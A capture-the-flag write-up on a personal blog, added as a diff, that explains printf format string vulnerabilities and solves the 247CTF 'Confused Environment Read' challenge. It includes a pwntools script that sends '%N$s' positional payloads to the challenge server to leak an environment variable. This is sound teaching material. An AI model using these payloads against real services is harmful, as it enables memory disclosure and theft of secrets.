@@ -1,0 +1,256 @@
+<!DOCTYPE html>
+<html lang="en-US">
+  <head>
+
+    <!-- Favicon -->
+    <link rel="icon" href="/favicon.ico" type="image/x-icon" />
+    <!-- Global site tag (gtag.js) - Google Analytics -->
+    <script async src="https://www.googletagmanager.com/gtag/js?id=UA-125438475-1"></script>
+    <script>
+      window.dataLayer = window.dataLayer || [];
+      function gtag(){dataLayer.push(arguments);}
+      gtag('js', new Date());
+
+      gtag('config', 'UA-125438475-1');
+    </script>
+
+    <meta charset='utf-8'>
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <link rel="stylesheet" href="/assets/css/style.css?v=bcbe59b97443d4208e1bb616f78a25aac6de24cf">
+
+    
+      <meta property="og:image:secure_url" content="http://localhost:4000/images/247ctf/pwnable/confused_environment_read/stack_format_string_explained_by_razvi.png" />
+    
+
+<!-- Begin Jekyll SEO tag v2.5.0 -->
+<title>247CTF - Confused Environment Read | RazviOverflow</title>
+<meta name="generator" content="Jekyll v3.7.3" />
+<meta property="og:title" content="247CTF - Confused Environment Read" />
+<meta name="author" content="Razvi" />
+<meta property="og:locale" content="en_US" />
+<meta name="description" content="247CTF Confused Environment Read (PWN) challenge explained in detail. We will see how to solve the challenge and understand the underlying concepts." />
+<meta property="og:description" content="247CTF Confused Environment Read (PWN) challenge explained in detail. We will see how to solve the challenge and understand the underlying concepts." />
+<link rel="canonical" href="http://localhost:4000/247ctf/confused-environment-read.html" />
+<meta property="og:url" content="http://localhost:4000/247ctf/confused-environment-read.html" />
+<meta property="og:site_name" content="RazviOverflow" />
+<meta property="og:image" content="http://localhost:4000/images/247ctf/pwnable/confused_environment_read/stack_format_string_explained_by_razvi.png" />
+<meta property="og:type" content="article" />
+<meta property="article:published_time" content="2021-02-23T00:00:00+01:00" />
+<script type="application/ld+json">
+{"description":"247CTF Confused Environment Read (PWN) challenge explained in detail. We will see how to solve the challenge and understand the underlying concepts.","author":{"@type":"Person","name":"Razvi"},"@type":"BlogPosting","url":"http://localhost:4000/247ctf/confused-environment-read.html","image":"http://localhost:4000/images/247ctf/pwnable/confused_environment_read/stack_format_string_explained_by_razvi.png","headline":"247CTF - Confused Environment Read","dateModified":"2021-02-23T00:00:00+01:00","datePublished":"2021-02-23T00:00:00+01:00","mainEntityOfPage":{"@type":"WebPage","@id":"http://localhost:4000/247ctf/confused-environment-read.html"},"@context":"http://schema.org"}</script>
+<!-- End Jekyll SEO tag -->
+
+
+  </head>
+
+  <body>
+
+    <header style="padding-top: 10px; padding-bottom: 10px; margin-bottom: 10px;">
+      <div class="container">
+        <h1>RazviOverflow</h1>
+        <h2 style="color: #666;">Exploit code, not people.</h2>
+
+        <section id="downloads">
+          
+          <a href="/" class="btn btn-root-page"><span class="icon"></span>Root page</a>
+          <a href="https://twitter.com/razvieu?lang=en" class="btn btn-twitter"><span class="icon"></span>Twitter</a>
+          <a href="http://github.com/RazviOverflow/razvioverflow.github.io" class="btn btn-github"><span class="icon"></span>View on GitHub</a>
+        </section>
+      </div>
+    </header>
+
+    <div class="container">
+
+      
+
+      <section id="title" style="margin-bottom: 0px;">
+        <h1 style="font-size: 30px; margin-bottom: 0px;">247CTF - Confused Environment Read</h1>
+        
+          <date style="font-size: 13px; color: #666;">Posted on 23 Feb 2021. 
+              <!-- 
+              
+              
+                Last modified on .
+               -->
+          </date>
+        
+      </section>
+
+      
+      <section id="tags">
+          <span>
+                
+                  
+                  <a href="/tags/247ctf"><nobr>247ctf</nobr></a>
+                
+                  
+                  <a href="/tags/assembly"><nobr>assembly</nobr></a>
+                
+                  
+                  <a href="/tags/ctf"><nobr>ctf</nobr></a>
+                
+                  
+                  <a href="/tags/tutorial"><nobr>tutorial</nobr></a>
+                
+                  
+                  <a href="/tags/walkthrough"><nobr>walkthrough</nobr></a>
+                
+                  
+                  <a href="/tags/debug"><nobr>debug</nobr></a>
+                
+                  
+                  <a href="/tags/reverse engineering"><nobr>reverse engineering</nobr></a>
+                
+                  
+                  <a href="/tags/exploiting"><nobr>exploiting</nobr></a>
+                
+                  
+                  <a href="/tags/pwn"><nobr>pwn</nobr></a>
+                
+                  
+                  <a href="/tags/binary exploitation"><nobr>binary exploitation</nobr></a>
+                
+                  
+                  <a href="/tags/confused environment read"><nobr>confused environment read</nobr></a>
+                
+                  
+                  <a href="/tags/format string"><nobr>format string</nobr></a>
+                
+          </span>
+      </section>
+      
+      <section align="justify" id="main_content">
+        <p><img src="/images/247ctf/pwnable/confused_environment_read/description.png" alt="247ctf0" /></p>
+
+<p>This binary exploitation challenge is, at the moment of writing this walkthrough, rated as <em>EASY</em> with a difficulty score of 2.22 out of 5.0. Its description states the following:</p>
+
+<blockquote>
+  <p>Can you abuse our confused environment service to read flag data hidden in an environment variable?</p>
+</blockquote>
+
+<p>There is no binary to download and reverse this time. Instead, we are given a URL and a port to connect to. In order to connect, I’ll be using <a href="https://en.wikipedia.org/wiki/Netcat">netcat</a> along with <a href="https://github.com/hanslub42/rlwrap">rlwrap</a>. In case you are wondering what rlwrap does, it basically wraps the readline commands and allows a user to use arrow keys with commands line netcat, avoiding the annoying and infamous <code class="highlighter-rouge">^[[D^[[A</code> and such.</p>
+
+<p>Connecting to the challenge is as easy as <code class="highlighter-rouge">rlwrap nc URL PORT</code></p>
+
+<p align="center">
+	<img src="/images/247ctf/pwnable/confused_environment_read/execution.png" />
+</p>
+
+<p>Given that we can only interact with the execution of the binary and we have no idea what the source code is, the natural step to follow is to try several inputs and see if it breaks, looking for possible vulnerabilities. As shown in the image above, the binary is vulnerable to <a href="https://en.wikipedia.org/wiki/Printf_format_string"><strong>FORMAT STRING</strong></a>. There are several <yellow>very good</yellow> technical papers or articles about the format string vulnerability, I’ll link some:</p>
+
+<ul>
+  <li>Format string vulns in gory detail, by Ron Bowes. <a href="https://blog.skullsecurity.org/2015/defcon-quals-babyecho-format-string-vulns-in-gory-detail">Link</a></li>
+  <li>Exploiting Format String vulnerabilities, by scut from Team Teso. <a href="https://cs155.stanford.edu/papers/formatstring-1.2.pdf">Link</a></li>
+  <li>Format string exploitation tutorial, by Saif El-Sherei. <a href="https://www.exploit-db.com/docs/english/28476-linux-format-string-exploitation.pdf">Link</a></li>
+  <li>Exploit 101 - Format Strings, by Alexandre Cheron. <a href="https://axcheron.github.io/exploit-101-format-strings/">Link</a></li>
+  <li>Format string attack, by OWASP. <a href="https://owasp.org/www-community/attacks/Format_string_attack">Link</a></li>
+  <li>Format string exploitation, by Fuzzysecurity. <a href="https://www.fuzzysecurity.com/tutorials/expDev/10.html">Link</a></li>
+  <li>Format string vulnerability, by Syracuse University. <a href="http://www.cis.syr.edu/~wedu/Teaching/cis643/LectureNotes_New/Format_String.pdf">Link</a></li>
+  <li>This one is also very good, but in Spanish. <a href="https://fundacion-sadosky.github.io/guia-escritura-exploits/format-string/5-format-string.html">Link</a></li>
+</ul>
+
+<p>You can also learn about format string in video format, <a href="https://www.youtube.com/results?search_query=liveoverflow+format+string">LiveOverflow</a>’s videos on the topic are very recommended.</p>
+
+<p>I will briefly introduce the format string vulnerability so everyone reading this can understand what is actually happening. If you want to go deeper into the topic, please read the articles linked above.</p>
+
+<p>A format string vulnerability happens when a printing function, like <code class="highlighter-rouge">printf</code>, that works with format specifiers, like <code class="highlighter-rouge">%d</code>, is misused. That is, the parameters passed to the function do not follow its intended behavior.</p>
+
+<p>For example, a correct use of the <code class="highlighter-rouge">printf</code> function is: <code class="highlighter-rouge">printf("Your name is %s", name);</code>, while the following example is vulnerable to format string: <code class="highlighter-rouge">printf(name);</code>. Imagine if the variable <code class="highlighter-rouge">name</code> is controlled by the user. A given user could input things like <code class="highlighter-rouge">%s</code> or <code class="highlighter-rouge">%x</code> (or any valid format specifier). The result would be memory leaking, abusing the format string vulnerability.</p>
+
+<p>Basically, the vulnerability happens because <code class="highlighter-rouge">printf</code> (and all of the functions within the family) have a variable number of arguments. The number of arguments is defined by the number of format specifiers (characters starting with <code class="highlighter-rouge">%</code>) within the format string itself. That is, a format string like <code class="highlighter-rouge">printf("Exploit %s, not %s.", "code", "people");</code> will expect two arguments and the function will retrieve them from the stack regardless the correctness of its invocation. In other words, the statement <code class="highlighter-rouge">printf("%x%x%x%x");</code> will print 4 arguments from the stack as hexadecimal, even though they were not specified when calling the function.</p>
+
+<p>There are several format specifiers we can use to leak information from the stack. In fact, <code class="highlighter-rouge">printf</code> family functions work with <em>format specifiers</em>, and several sub-specifiers like <em>flags</em>, <em>width</em>, <em>precision</em> or <em>length</em> following the <code class="highlighter-rouge">%[flags][width][.precision][length]specifier</code> pattern. I recommend you to read this <a href="https://www.cplusplus.com/reference/cstdio/printf/">documentation</a> to find out all the valid specifiers. The next image shows the most common <strong>format specifiers</strong> when exploiting a format string vulnerability (<a href="https://cs155.stanford.edu/papers/formatstring-1.2.pdf">Source</a>).</p>
+
+<p align="center">
+	<img src="/images/247ctf/pwnable/confused_environment_read/format_string_specifiers.png" />
+</p>
+
+<p>Please note that some specifiers work with pointers. That is, they expect a pointer and, as such, they will <em>dereference</em> (or try to) the address they point to.</p>
+
+<p>Leveraging a format string vulnerability to leak memory data is possible because functions assume the stack is configured according to the number of format specifiers they will read from the stack.</p>
+
+<p>Specifically, stack’s behavior when exploiting the vulnerability is shown in the image below. (<a href="http://www.cis.syr.edu/~wedu/Teaching/cis643/LectureNotes_New/Format_String.pdf">Source</a>)</p>
+
+<p align="center">
+	<img src="/images/247ctf/pwnable/confused_environment_read/stack_format_string.png" />
+</p>
+
+<p>In order to depict the behavior of the stack and the internal <code class="highlighter-rouge">printf</code>’s pointer, I drawn the next figure. Please bear in mind that the behavior of the function is the same, regardless of the vulnerability. What differs is the intended data being printed or the actual leaking of information.</p>
+
+<p align="center">
+	<img src="/images/247ctf/pwnable/confused_environment_read/stack_format_string_explained_by_razvi.png" />
+</p>
+
+<p>Another important thing to note is that <code class="highlighter-rouge">printf</code> functions allow the use of <a href="https://stackoverflow.com/questions/6322540/how-do-positional-arguments-like-1-work-with-printf">positional parameters</a>.</p>
+
+<p>Now, sticking to our challenge, in order to abuse the vulnerability and leak memory contents, we can make use of the positional specifier and the string format specifier. As it was aforementioned, the <code class="highlighter-rouge">%s</code> format specifier expects a pointer to a string. That is, the address will be dereferenced and if it is invalid, the program will crash (<em>netcat connection will close</em>).</p>
+
+<p>Since we don’t control what addresses are placed on the stack and neither can we debug it, my approach was to simply leak each and every address from the stack. That is, iterate and step through every position following the next pattern: <code class="highlighter-rouge">%{index}$s</code> where <code class="highlighter-rouge">index starts at 1</code>. In the next execution, <code class="highlighter-rouge">index = index + 1</code> and so forth. This pattern translated to a format specifier with the corresponding positional argument is as simple as <code class="highlighter-rouge">$1$x</code>.</p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="c"># RazviOverflow</span>
+<span class="c"># Python3</span>
+
+<span class="kn">from</span> <span class="nn">pwn</span> <span class="kn">import</span> <span class="o">*</span>
+
+<span class="c"># Iterate through positions 1 to 199</span>
+<span class="k">for</span> <span class="n">index</span> <span class="ow">in</span> <span class="nb">range</span><span class="p">(</span><span class="mi">1</span><span class="p">,</span><span class="mi">200</span><span class="p">):</span>
+	<span class="n">payload</span> <span class="o">=</span> <span class="s">"</span><span class="si">%</span><span class="s">{}$s"</span><span class="o">.</span><span class="n">format</span><span class="p">(</span><span class="n">index</span><span class="p">)</span>
+
+	<span class="c"># Establish connection</span>
+	<span class="n">binary</span> <span class="o">=</span> <span class="n">remote</span><span class="p">(</span><span class="s">"XXX.247ctf.com"</span><span class="p">,</span> <span class="mo">00000</span><span class="p">)</span>
+	<span class="n">binary</span><span class="o">.</span><span class="n">recv</span><span class="p">()</span>
+	<span class="n">binary</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="n">payload</span><span class="p">)</span>
+	<span class="n">response</span> <span class="o">=</span> <span class="n">binary</span><span class="o">.</span><span class="n">recv</span><span class="p">()</span>
+
+	<span class="c"># In case there is en error or EOF is received, </span>
+	<span class="c"># we close connection and continue leaking next position</span>
+	<span class="k">try</span><span class="p">:</span>
+		<span class="k">if</span> <span class="n">b</span><span class="s">"247CTF"</span> <span class="ow">in</span> <span class="n">response</span><span class="p">:</span>
+			<span class="k">print</span><span class="p">(</span><span class="s">"[+] Found flag at position {}."</span><span class="o">.</span><span class="n">format</span><span class="p">(</span><span class="n">index</span><span class="p">))</span>
+			<span class="k">print</span><span class="p">(</span><span class="n">response</span><span class="p">)</span>
+			<span class="k">break</span>
+	<span class="k">except</span> <span class="nb">Exception</span> <span class="k">as</span> <span class="n">ex</span><span class="p">:</span>
+		<span class="n">binary</span><span class="o">.</span><span class="n">close</span><span class="p">()</span>
+</code></pre></div></div>
+
+<p>Executing the exploit that abuses the vulnerability and leaks the memory, we will eventually leak the corresponding environment variable.</p>
+
+<p align="center">
+	<img src="/images/247ctf/pwnable/confused_environment_read/exploited.png" />
+</p>
+
+<p>I hope you enjoyed my write-up. I’d be delighted to know whether it helped you progress and learn new things. Do not hesitate to reach me out via <a href="https://twitter.com/Razvieu">Twitter</a>. I’m always eager to learn new things and help others out :)</p>
+
+<h2 id="more-challenges">More challenges</h2>
+<ul>
+  <li>Click <a href="/247ctf">here</a> to see 247CTF index.</li>
+</ul>
+
+
+        
+          <div id="disqus_thread"></div>
+  <script type="text/javascript">
+    var disqus_config = function () {
+      // Here is an example,
+      // this.page.url = "https://poanchen.github.io/blog/2017/07/27/how-to-add-disqus-to-your-jekyll-site";
+      this.page.url = "http://localhost:4000/247ctf/confused-environment-read.html";
+      this.page.identifier = "/247ctf/confused-environment-read.html";
+    };
+
+
+    (function() { // DON'T EDIT BELOW THIS LINE
+      var d = document, s = d.createElement('script');
+        s.src = 'https://razvioverflow.disqus.com/embed.js';
+      s.setAttribute('data-timestamp', +new Date());
+      (d.head || d.body).appendChild(s);
+    })();
+  </script>
+  <noscript>
+    Please enable JavaScript to view the <a href="https://disqus.com/?ref_noscript">comments powered by Disqus.</a>
+  </noscript>
+        
+      </section>
+    </div>
+  </body>
+</html>
